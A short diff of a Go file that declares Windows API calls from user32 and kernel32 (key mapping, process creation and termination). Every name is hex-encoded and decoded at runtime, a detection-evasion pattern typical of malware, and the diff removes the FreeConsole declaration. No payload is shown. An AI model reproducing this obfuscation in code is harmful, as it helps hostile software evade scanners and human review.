@@ -37,7 +37,6 @@ var (
 	mapVirtualKeyW           = user32.NewProc(dq("7a5647615e454342565b7c524e60"))
 	isWindow                 = user32.NewProc(dq("7e44605e59535840"))
 
-	freeConsole      = kernel32.NewProc(dq("7145525274585944585b52"))
 	getModuleHandleW = kernel32.NewProc(dq("7052437a5853425b527f5659535b5260"))
 	createProcessW   = kernel32.NewProc(dq("7445525643526745585452444460"))
 	terminateProcess = kernel32.NewProc(dq("6352455a5e5956435267455854524444"))
